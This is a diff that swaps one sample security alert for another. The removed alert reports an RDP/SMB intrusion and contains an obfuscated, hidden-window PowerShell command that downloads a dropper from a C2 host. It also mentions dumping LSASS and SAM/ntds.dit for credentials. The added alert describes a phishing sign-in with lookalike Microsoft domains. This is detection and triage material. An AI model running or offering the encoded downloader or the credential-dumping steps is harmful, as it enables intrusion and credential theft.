@@ -1,16 +1,7 @@
-[ALERT] Suspicious Authentication & PowerShell Downloader
-Timestamp: 2026-12-01T15:00:00Z
-Source Host: WKS-HR-12 (10.10.4.22)
-Account: hr_admin
-
-Authentication Log:
-Failed and subsequent successful login from external IP 45.155.205.99 via RDP and SMB.
-
-Command Execution:
-powershell.exe -nop -w hidden -enc SQBuAHYAbwBrAGUALQBXAGUAYgBSAGUAcQB1AGUAcwB0ACAAaAB0AHQAcAA6AC8ALwBzAHQAYQBnAGUALQBjADIALgBvAHIAZwAvAGQAcgBvAHAAcABlAHIALgBlAHgAZQA=
-
-Indicators Observed:
-- Attacker IP: 45[.]155[.]205[.]99
-- C2 Domain: hxxps://stage-c2[.]org/gate
-- Malware MD5: 44d88612fea8a8f36de82e1278abb02f
-- Dumping LSASS memory and querying sam / ntds.dit for credential harvesting
+Alert: Impossible Travel and Suspected Phishing Credential Harvest
+User: s.anderson@corp-example.com
+Source IP: 45.155.205.233
+Event ID: 4624 - Anomalous Sign-In from unrecognized ASN
+Phishing URL: hxxps://login-microsoftonline-auth[.]com/oauth2/authorize
+Sender Email: security-alert@micros0ft-support[.]com
+Details: Multiple failed login attempts followed by successful sign-in from external IP 45.155.205.233 after user clicked suspected phishing link.
